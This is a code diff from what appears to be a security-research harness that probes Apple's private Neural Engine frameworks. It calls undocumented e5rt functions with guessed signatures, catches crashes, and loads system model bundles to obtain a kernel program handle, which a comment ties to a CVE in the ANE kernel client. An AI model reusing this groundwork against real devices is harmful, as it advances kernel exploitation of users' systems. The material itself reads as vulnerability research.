@@ -5437,6 +5437,137 @@ have_lib:;
                     sum_line("e5rt: canon %s%d surf CRASH caught", pnam[pi], pi);
                 }
             }
+            // ===== FUNCTION-LEVEL fallback =====
+            // op-level ports may reject binds; program_function exposes
+            // extern ports + surface/tensor descs by name/index (3-arg API,
+            // confirmed by disasm: {vtable,a0,a1,a2} -> dispatcher).
+            {
+                void *f_isd = dlsym(esp, "e5rt_program_function_retain_input_surface_desc");
+                void *f_osd = dlsym(esp, "e5rt_program_function_retain_output_surface_desc");
+                void *f_itd = dlsym(esp, "e5rt_program_function_retain_input_tensor_desc");
+                void *f_otd = dlsym(esp, "e5rt_program_function_retain_output_tensor_desc");
+                void *f_eip = dlsym(esp, "e5rt_program_function_retain_extern_input_io_port");
+                void *f_eop = dlsym(esp, "e5rt_program_function_retain_extern_output_io_port");
+                void *f_ein = dlsym(esp, "e5rt_program_function_get_extern_input_names");
+                void *f_eon = dlsym(esp, "e5rt_program_function_get_extern_output_names");
+                void *f_rso = dlsym(esp, "e5rt_io_port_retain_surface_object");
+                void *f_ecs = dlsym(esp, "e5rt_error_code_get_string");
+                sum_line("e5rt: fnlvl isd=%p osd=%p itd=%p otd=%p eip=%p eop=%p ein=%p eon=%p rso=%p ecs=%p",
+                         f_isd, f_osd, f_itd, f_otd, f_eip, f_eop, f_ein, f_eon, f_rso, f_ecs);
+                // extern names: try (func,&cnt,&names) then (func,&names,&cnt)
+                char **inn = NULL, **onn = NULL;
+                uint64_t nic = 0, noc = 0;
+                int ein_ok = 0, eon_ok = 0;
+                if (f_ein && sigsetjmp(g_e5jb, 1) == 0) {
+                    typedef int32_t (*gn3_t)(void *, uint64_t *, char ***);
+                    int32_t x = ((gn3_t)f_ein)(func, &nic, &inn);
+                    sum_line("e5rt: fnlvl ein(cnt,names) rc=%#x cnt=%llu names=%p",
+                             x, (unsigned long long)nic, inn);
+                    if ((!inn || !nic) && sigsetjmp(g_e5jb, 1) == 0) {
+                        nic = 0; inn = NULL;
+                        typedef int32_t (*gn3b_t)(void *, char ***, uint64_t *);
+                        x = ((gn3b_t)f_ein)(func, &inn, &nic);
+                        sum_line("e5rt: fnlvl ein(names,cnt) rc=%#x cnt=%llu names=%p",
+                                 x, (unsigned long long)nic, inn);
+                    }
+                    ein_ok = (x == 0 && nic > 0 && inn);
+                } else if (f_ein) sum_line("e5rt: fnlvl ein CRASH caught");
+                if (f_eon && sigsetjmp(g_e5jb, 1) == 0) {
+                    typedef int32_t (*gn3_t)(void *, uint64_t *, char ***);
+                    int32_t x = ((gn3_t)f_eon)(func, &noc, &onn);
+                    sum_line("e5rt: fnlvl eon(cnt,names) rc=%#x cnt=%llu names=%p",
+                             x, (unsigned long long)noc, onn);
+                    if ((!onn || !noc) && sigsetjmp(g_e5jb, 1) == 0) {
+                        noc = 0; onn = NULL;
+                        typedef int32_t (*gn3b_t)(void *, char ***, uint64_t *);
+                        x = ((gn3b_t)f_eon)(func, &onn, &noc);
+                        sum_line("e5rt: fnlvl eon(names,cnt) rc=%#x cnt=%llu names=%p",
+                                 x, (unsigned long long)noc, onn);
+                    }
+                    eon_ok = (x == 0 && noc > 0 && onn);
+                } else if (f_eon) sum_line("e5rt: fnlvl eon CRASH caught");
+                if (nic > 8) nic = 8; if (noc > 8) noc = 8;
+                if (sigsetjmp(g_e5jb, 1) == 0) {
+                    for (uint64_t q = 0; q < nic; q++)
+                        sum_line("e5rt: fnlvl inname[%llu]=%s",
+                                 (unsigned long long)q,
+                                 (inn && inn[q]) ? inn[q] : "?");
+                    for (uint64_t q = 0; q < noc; q++)
+                        sum_line("e5rt: fnlvl outname[%llu]=%s",
+                                 (unsigned long long)q,
+                                 (onn && onn[q]) ? onn[q] : "?");
+                } else sum_line("e5rt: fnlvl name-print CRASH caught");
+                // for each extern port: get io_port (by index AND by name),
+                // then surface_desc -> surface_object_alloc -> bind_surface
+                for (int side = 0; side < 2; side++) {
+                    void *f_ep = side ? f_eop : f_eip;
+                    void *f_d  = side ? f_osd : f_isd;
+                    void *f_td = side ? f_otd : f_itd;
+                    uint64_t nc = side ? noc : nic;
+                    char **names = side ? onn : inn;
+                    int names_ok = side ? eon_ok : ein_ok;
+                    if (!f_ep && !f_d) continue;
+                    for (uint64_t q = 0; q < nc; q++) {
+                        // arg1 candidates: index-as-int, name string
+                        for (int mode = 0; mode < 2; mode++) {
+                            if (mode == 1 && !names_ok) continue;
+                            void *arg1 = mode == 0 ? (void *)(uintptr_t)q
+                                : (names && names[q] ? (void *)names[q] : NULL);
+                            if (mode == 1 && !arg1) continue;
+                            void *fp = NULL;
+                            if (f_ep && sigsetjmp(g_e5jb, 1) == 0) {
+                                typedef int32_t (*rp3_t)(void *, void *, void **);
+                                int32_t x = ((rp3_t)f_ep)(func, arg1, &fp);
+                                sum_line("e5rt: fnlvl %s ep q%llu mode%d rc=%#x port=%p",
+                                         side ? "out" : "in", (unsigned long long)q,
+                                         mode, x, fp);
+                                if (x == 0 && fp) {
+                                    // try port-level retain_surface_desc
+                                    void *sd2 = NULL;
+                                    if (e_rsd && sigsetjmp(g_e5jb, 1) == 0) {
+                                        typedef int32_t (*rsd_t)(void *, void **);
+                                        int32_t y = ((rsd_t)e_rsd)(fp, &sd2);
+                                        sum_line("e5rt: fnlvl port rsd rc=%#x sd=%p", y, sd2);
+                                    }
+                                    // function-level surface desc
+                                    void *sd3 = NULL;
+                                    if (f_d && sigsetjmp(g_e5jb, 1) == 0) {
+                                        typedef int32_t (*rd3_t)(void *, void *, void **);
+                                        int32_t y = ((rd3_t)f_d)(func, arg1, &sd3);
+                                        sum_line("e5rt: fnlvl func sd rc=%#x sd=%p", y, sd3);
+                                        if ((!sd2 || sd2 == (void *)-1) && sd3)
+                                            sd2 = sd3;
+                                    }
+                                    void *sobj = NULL;
+                                    if (sd2 && e_sa && sigsetjmp(g_e5jb, 1) == 0) {
+                                        typedef int32_t (*sa_t)(void **, void *, uint32_t);
+                                        int32_t y = ((sa_t)e_sa)(&sobj, sd2, 0);
+                                        sum_line("e5rt: fnlvl salloc rc=%#x obj=%p", y, sobj);
+                                    }
+                                    if (sobj && s2[30] && sigsetjmp(g_e5jb, 1) == 0) {
+                                        typedef int32_t (*sb_t)(void *, void *);
+                                        int32_t y = ((sb_t)s2[30])(fp, sobj);
+                                        sum_line("e5rt: fnlvl sbind rc=%#x err=%s ***%s***",
+                                                 y, y ? E5_LASTERR() : "-",
+                                                 y == 0 ? " BIND OK" : "");
+                                    }
+                                    if (f_rso && sigsetjmp(g_e5jb, 1) == 0) {
+                                        typedef int32_t (*rso_t)(void *, void **);
+                                        void *cur = NULL;
+                                        int32_t y = ((rso_t)f_rso)(fp, &cur);
+                                        sum_line("e5rt: fnlvl retain_surf_obj rc=%#x obj=%p",
+                                                 y, cur);
+                                    }
+                                }
+                            } else if (f_ep) {
+                                sum_line("e5rt: fnlvl %s ep q%llu mode%d CRASH",
+                                         side ? "out" : "in",
+                                         (unsigned long long)q, mode);
+                            }
+                        }
+                    }
+                }
+            }
             // stash canon-bound buffers into the sweep arrays so execute
             // path sees them (inputs: first ih entries; outputs follow)
             for (int i = 0; i < ih && i < 8; i++)
@@ -5871,6 +6002,66 @@ have_lib:;
             }
         } else {
             sum_line("e5rt: compiler syms missing, skip MIL compile");
+        }
+    }
+    // ===== ANEC path: feed the E5 bundle to _ANEModel/_ANEClient =====
+    // e5rt loads the bundle fine; ANEC may map it to a kernel
+    // programHandle usable by H11ANEInDirectPathClient (CVE-2026-43748).
+    {
+        void *ane_fw2 = dlopen("/System/Library/PrivateFrameworks/"
+                               "AppleNeuralEngine.framework/AppleNeuralEngine",
+                               RTLD_NOW);
+        Class AC2 = NSClassFromString(@"_ANEClient");
+        Class AM2 = NSClassFromString(@"_ANEModel");
+        sum_line("e5rt: anec fw=%p AC=%p AM=%p", ane_fw2, AC2, AM2);
+        if (ane_fw2 && AC2 && AM2) {
+            id anec2 = [AC2 performSelector:@selector(sharedConnection)];
+            sum_line("e5rt: anec2=%p", anec2);
+            NSString *cands_e5[] = {
+                @"/System/Library/ImagingNetworks/personsemantics-preview.H11.E5.espresso.bundle",
+                @"/System/Library/ImagingNetworks/personsemantics-u8-v3.H11.E5.espresso.bundle",
+                @"/System/Library/ImagingNetworks/smartcam_5_2_0.H11.E5.espresso.bundle",
+                nil };
+            NSString *docd = [NSSearchPathForDirectoriesInDomains(
+                NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+            NSString *local_bundle = docd ? [docd
+                stringByAppendingPathComponent:@"pv.H11.E5.espresso.bundle"] : nil;
+            for (int ci = -1; ci < 3; ci++) {
+                NSString *base = ci < 0 ? local_bundle : cands_e5[ci];
+                if (!base) continue;
+                NSArray *paths = @[ base,
+                    [base stringByAppendingPathComponent:@"H11.bundle"],
+                    [base stringByAppendingPathComponent:@"H11.bundle/H11.e5"],
+                    [base stringByAppendingPathComponent:@"H11.bundle/main/segment_0__ane/net.hwx"] ];
+                for (NSUInteger pi = 0; pi < paths.count; pi++) {
+                    NSString *p = paths[pi];
+                    BOOL isDir = [[NSFileManager defaultManager]
+                        fileExistsAtPath:p isDirectory:&(BOOL){YES}];
+                    NSURL *u = [NSURL fileURLWithPath:p isDirectory:isDir];
+                    NSString *key = [NSString stringWithFormat:@"e5probe/%d/%lu",
+                                     ci, (unsigned long)pi];
+                    for (int mt = 0; mt < 2; mt++) {
+                        NSDictionary *o = @{
+                            @"kANEFModelCacheIdentifierUsingSourceURLKey": @YES,
+                            @"kANEFModelType": mt ? @"kANEFModelPreCompiled"
+                                                 : @"kANEFModelMIL",
+                        };
+                        id md = ((id (*)(id,SEL,id,id,id,id))objc_msgSend)(
+                            AM2, @selector(modelAtURLWithSourceURL:sourceURL:key:cacheURLIdentifier:),
+                            u, u, key, nil);
+                        if (!md) { sum_line("e5rt: anec md nil %s mt%d", p.UTF8String, mt); continue; }
+                        NSError *er = nil;
+                        BOOL ok = ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+                            anec2, @selector(doLoadModel:options:qos:error:), md, o, 2, &er);
+                        unsigned long long ph = 0;
+                        @try { ph = ((unsigned long long (*)(id,SEL))objc_msgSend)(
+                                  md, @selector(programHandle)); } @catch (...) {}
+                        sum_line("e5rt: anec %s mt%d ok=%d handle=%#llx err=%s",
+                                 p.UTF8String, mt, ok, ph, nserr_str(er));
+                        if (ph) sum_line("e5rt: *** PROGRAMHANDLE %#llx ***", ph);
+                    }
+                }
+            }
         }
     }
 out:
